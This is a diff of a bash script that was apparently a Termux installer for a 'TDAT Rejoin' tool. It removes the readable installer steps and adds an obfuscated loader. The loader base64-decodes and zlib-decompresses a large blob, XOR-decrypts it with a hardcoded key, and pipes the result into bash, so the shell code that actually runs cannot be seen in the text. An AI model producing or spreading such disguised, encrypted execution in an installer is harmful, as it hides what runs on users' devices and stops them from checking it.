@@ -1,176 +1,82 @@
 #!/bin/bash
 
-set +m
-
-# ═══════════════ MÀU SẮC ═══════════════
-C="\033[96m"
-G="\033[92m"
-Y="\033[93m"
-R="\033[91m"
-W="\033[97m"
-M="\033[95m"
-B="\033[1m"
-D="\033[2m"
-X="\033[0m"
-
-# ═══════════════ TIMER NỘI BỘ (KHÔNG DÙNG SLEEP) ═══════════════
-_SPIN_FIFO="${TMPDIR:-$HOME}/.tdat_spin_$$"
-rm -f "$_SPIN_FIFO" 2>/dev/null || true
-mkfifo "$_SPIN_FIFO" 2>/dev/null || true
-if [ -p "$_SPIN_FIFO" ]; then
-    exec 9<>"$_SPIN_FIFO"
-    rm -f "$_SPIN_FIFO"
-    spin_wait() { read -r -t "${1:-0.08}" -u 9 2>/dev/null || true; }
-else
-    spin_wait() { sleep "${1:-0.08}" 2>/dev/null || true; }
-fi
-
-# ═══════════════ HÀM VẼ GIAO DIỆN ═══════════════
-draw_header() {
-    clear
-    echo ""
-    echo -e " ${C}${B}╔══════════════════════════════════════════╗${X}"
-    echo -e " ${C}${B}║         ${M}${B}▐█▛▌ TDAT REJOIN ▐█▛▌${C}${B}            ║${X}"
-    echo -e " ${C}${B}║       ${D}Auto Installer · Termux · v2.1${C}${B}     ║${X}"
-    echo -e " ${C}${B}╚══════════════════════════════════════════╝${X}"
-    echo ""
-}
-
-draw_step() {
-    local step=$1
-    local total=$2
-    local title="$3"
-
-    draw_header
-    echo -e " ${C}┌──────────────────────────────────────────┐${X}"
-    printf " ${C}│${X} ${W}${B}BƯỚC %d/%d:${X} ${G}${B}%-31s${C}│${X}\n" "$step" "$total" "$title"
-    echo -e " ${C}└──────────────────────────────────────────┘${X}"
-    echo ""
-}
-
-log_info()    { echo -e "  ${C}➜${X} ${W}$1${X}"; }
-log_success() { echo -e "  ${G}✔${X} ${G}$1${X}"; }
-log_warn()    { echo -e "  ${Y}⚠${X} ${Y}$1${X}"; }
-log_error()   { echo -e "  ${R}✘${X} ${R}$1${X}"; }
-
-run_spin() {
-    local msg="$1"
-    shift
-    local frames=('⠋' '⠙' '⠹' '⠸' '⠼' '⠴' '⠦' '⠧' '⠇' '⠏')
-    local i=0
-
-    local cols
-    cols=$(tput cols 2>/dev/null || echo 44)
-    local max_len=$(( cols - 6 ))
-    [ "$max_len" -lt 18 ] && max_len=18
-
-    local disp="$msg"
-    if [ "${#disp}" -gt "$max_len" ]; then
-        disp="${disp:0:$((max_len - 3))}..."
-    fi
-
-    "$@" > /dev/null 2>&1 &
-    local pid=$!
-
-    tput civis 2>/dev/null || true
-    while kill -0 "$pid" 2>/dev/null; do
-        printf "\r\033[K  ${C}%s${X} ${W}%s${X}" "${frames[$i]}" "$disp"
-        i=$(( (i + 1) % ${#frames[@]} ))
-        spin_wait 0.08
-    done
-    wait "$pid" 2>/dev/null
-    local rc=$?
-    tput cnorm 2>/dev/null || true
-
-    printf "\r\033[K"
-    if [ $rc -eq 0 ]; then
-        log_success "$msg"
-    else
-        log_error "$msg"
-    fi
-    return $rc
-}
-
-install_python_auto() {
-    export DEBIAN_FRONTEND=noninteractive
-    if ! command -v python > /dev/null 2>&1; then
-        yes | pkg install python -y > /dev/null 2>&1 || return 1
-    fi
-    if ! python -c "import PIL" > /dev/null 2>&1; then
-        yes | pkg install python-pillow -y > /dev/null 2>&1 || true
-    fi
-    if ! python -c "import PIL" > /dev/null 2>&1; then
-        python -m ensurepip --upgrade > /dev/null 2>&1 || true
-        pip install --upgrade pip > /dev/null 2>&1 || true
-        pip install Pillow > /dev/null 2>&1 || return 1
-    fi
-    return 0
-}
-
-wait_storage_permission() {
-    local t=0
-    while [ ! -d "$HOME/storage/shared" ] && [ $t -lt 25 ]; do
-        spin_wait 0.4
-        t=$((t + 1))
-    done
-    [ -d "$HOME/storage/shared" ]
-}
-
-# ═══════════════════════════════════════════════════════
-# BẮT ĐẦU CÀI ĐẶT
-# ═══════════════════════════════════════════════════════
-export DEBIAN_FRONTEND=noninteractive
-
-# ─── BƯỚC 1: CẤP QUYỀN BỘ NHỚ ───
-draw_step 1 4 "Cấp quyền truy cập bộ nhớ"
-cd ~ || exit 1
-
-if [ -e "$HOME/storage" ]; then
-    rm -rf "$HOME/storage"
-fi
-
-termux-setup-storage
-log_warn "Vui lòng bấm 'Cho phép' (Allow) trên điện thoại..."
-run_spin "Đang chờ cấp quyền bộ nhớ..." wait_storage_permission
-spin_wait 0.6
-
-# ─── BƯỚC 2: CẬP NHẬT HỆ THỐNG ───
-draw_step 2 4 "Cập nhật hệ thống Termux"
-run_spin "Đang cập nhật gói (pkg update)..." \
-    bash -c 'yes | pkg update -y'
-run_spin "Đang nâng cấp hệ thống (pkg upgrade)..." \
-    bash -c 'yes | pkg upgrade -y -o Dpkg::Options::="--force-confdef" -o Dpkg::Options::="--force-confold"'
-spin_wait 0.6
-
-# ─── BƯỚC 3: CÀI ĐẶT PACKAGE & PYTHON AUTO ───
-draw_step 3 4 "Cài đặt hệ thống & Python Auto"
-run_spin "Đang cài curl, procps, tsu..." \
-    bash -c 'yes | pkg install curl procps tsu -y'
-run_spin "Đang tự động cài Python & Pillow..." install_python_auto
-spin_wait 0.6
-
-# ─── BƯỚC 4: TẢI FILE TOOL ───
-draw_step 4 4 "Tải file Tool-Rejoin.py"
-mkdir -p /sdcard/Download
-run_spin "Đang tải Tool-Rejoin.py từ GitHub..." \
-    curl -fsSL "https://raw.githubusercontent.com/tdat-0303/Tool-Rejoin/refs/heads/main/Tool-Rejoin.py" \
-    -o /sdcard/Download/Tool-Rejoin.py
-
-if [ ! -s "/sdcard/Download/Tool-Rejoin.py" ]; then
-    log_error "Tải file thất bại! Kiểm tra mạng hoặc quyền bộ nhớ."
-    exit 1
-fi
-spin_wait 0.8
-
-# ═══════════════ HOÀN TẤT ═══════════════
-draw_header
-
-echo -e " ${G}${B}╔══════════════════════════════════════════╗${X}"
-echo -e " ${G}${B}║      ✔ CÀI ĐẶT HOÀN TẤT THÀNH CÔNG ✔     ║${X}"
-echo -e " ${G}${B}╚══════════════════════════════════════════╝${X}"
-echo ""
-echo -e " ${Y}${B}▶ LỆNH CHẠY TOOL:${X}"
-echo -e " ${C}  cd /sdcard/Download && python Tool-Rejoin.py${X}"
-echo ""
-echo -e " ${D} Chúc bạn sử dụng tool vui vẻ! · TDAT Dev${X}"
-echo ""
+python3 -c '
+import base64,zlib,sys
+key=bytes([239,52,12,21,13,38,87,222,140,16,168,244,210,131,13,239])
+d=base64.b64decode("""
+eNrFWGlUU9favqulwdbSutqI1dtelWEpmiMxEAGRQVEZvAWJgBSkZsRECIIaMkCmoiFERBnUmJAl
+IQoIIQaspGWGopRCPFojpRYrosEJDAQFarmH7+SA1Wvv/X7dtfpzr7P3Pvt99vM+7/PunoXObGoI
+p3GE0gr1jdKV4FLSUnva3ulry5SdOfW+Xxn9t6105+0ZadmWf6VFbV/3o+N2V/+F7z9o4csgUbP7
+xTv2AeGei9ZPS4JP9OZd9O//2sGX445Zck/3T3nn3T7PW185onZi7eY/bXEevwyvr5pbP3wXV6q1
+qCPv9NvvdCXaJZhuBE01FfdvKzufsdbLLeHtwv6ou2UPdW7lJdxQutM85/oR6mR26WOKvnvBmqXC
+bezxx1jZtaPXEsrUSWG7tjFYUPOa7OOG505iRSwRnxbHroRoRqjlYZIkJx7j5ca1y7v85WSt8vIm
+I4jCrWcELR8bpHXIrTNpoHIrN9U+Yi30E/bwIavaTd9I3RJPIP5D/h1Oev6Rhpsti0PhARS74Rmr
+2/SkxcPYnbR7y2b6PPnlmAe9fRoABLeS8MsC2dMVEb+fVRoJ58v2B3nZo9iQltKnauzn5UkCXTYA
+CWzto7Qe08wY0K5Er1mbvog53ugv77mgBtoVaDw+4BNO/aPEbEW5hQQWhmBIwh04s5ZZmt88SjeD
+aAxeEOOvv7GnS1VW5QIWoYVcetAKSOd54/JDnV/bnffTvAA0Y+wh69dfGidIWWBIKp4b5dRgwN6E
+vn5sbz6ylUkmhONaHrJu9f+uSUf2SwnDtUBLpCarhp6bDePjjoHPizWeqh8G2mXoNXi3BLSmIulx
+DtbxtAPv7FORqqM9POWwt2PwxxaesPf0YcvFzg2LRWGkTSS50EFdPCmvu7TtU6sfFeuo+l/P53RH
+RNH/+/mKQVs88P1AFUnmnImpiAKH0uJJpe5SyCKrP8f6U6iuAf3l9mDGP45rrf5U7MLDDtwLT7PE
+b2FUY5436i7Y7m9uvdbqR5uYii4w+tvGuKb7QunPBo072B0RQXdLWKhJOewD42WbvzIlNN6xakoo
+bWoc5eZlxTL2APcHoD7WrdPlvwNALJq3wnnRgXMgM/fYcQjZf1JuOHDOxJRBtvWynVQeMB8H6bC5
+x/Iht6Lq0KeiU38dvrPzG944nx3LNLak9HjJIE9fHMiguX7IPifBwnyxkHPzYjGJ3KAV9yqWl9rw
+yBLtZHIBgnflSOaJawM5tniJvJRgX2iK2y83NLt39zuiltrwfUjuyjr6hJ53JFKAjB8daFVadXTQ
+COMZHn8p7G/WDQexi446ZHz9VHy047svUw6tdNz6tiVjX6/8hKX2pw2fHA8jEkin9zmU5E6eLrsU
+9v7/er4o95gMckfygx/lr59Kl/Zay9O1Bb3yU24JH2q0njc0F8rTqwvSf6gfVhlVWnzPL5MPvLqL
+ktNgPi5A+Dip8/+1eAE7JrXju10VSaM5eSPuoHGBkESPYcH52q8sGyQZQceVJCrBt0H3Kv+86SgW
+zN8nOdhFp/+6+Gfns9/IN6PRP22pfZj3tze4VwqaYP2B8UkBgjzr7mEP51vVAJIflm+6X0yG3DRN
+TMUVdL+zMiU6nmXTL3nTfUKxYue+VEG0cFKbJM2veUIG2yMxXgDqwLluZhh9a3m6oQC+/7D4AxYb
+XqPfAAXmWMp+QuQ67aC32MavIjByH5+M4jVocVJ4/6gCB512bbpgFYzXWM5ErVuRIXTNGiA+ofYe
+ezK/ZIys6vwMzt8EdoOF02maGQKMtnzdHX9pE9rzhvaCxq2oKXSli+0+daulOX05QoU4SUijhtjO
+9xqft7l8W4PLvTyK8FnIpwY6m7Qw/5uHU/Ky0Hv3JG/DVdd4H3PcP28V+H2vNncVKnUD5vwx03NS
+9c7v0asnqxWpUJV1XuBzzSqHiILV+FUdk9wqLDzfDpmvWPVhAoyvVN40kJwFJqx1tUfw7lDWDJLA
+3HhiIlI/DnTK1c1uncrNXBKwxbt2Bqv44V8P6Kdb47hcEmp1qZbVXdyk8fnlCqJXvjWWtA5TyyBL
+nxVJXun2gRCyCDuyrTrgZ/AzVyTffoLr5dx3L2C+b6V2+XHTMc3qLvALJpMQhtPXLD8OIfUslpKe
+HMauN1P6ukbLicVSR6T+GR5jx02j5ek9RxKEtFQ79vgTqrR34mnyKX0sI8Md9Z5ZS23Nb8x5qace
+hhniid6JKYakePM6V6+3hBN3065VNQ9RwHZ0wAaXeO5oKQ7BO0fij+w/XbFdZhrWOB2RbXLO4IT5
+wvU877L1nL1tPy55y7paLbHtuKUcYzbb9iesqJrCdqvOPhaAt99zTqNv5+h/y+ww6WYApWojA4n3
+d06b3KBJlGTFYrz9UKwX09yeXmuNR+uRSN56yg7fWgO2R9n3Uv9jXA2D1Kum0TtCxM9sRbFfTO64
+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
+""")
+d=zlib.decompress(d)
+d=bytes([b^key[i%16] for i,b in enumerate(d)])
+print(d.decode(), end="")
+' | bash
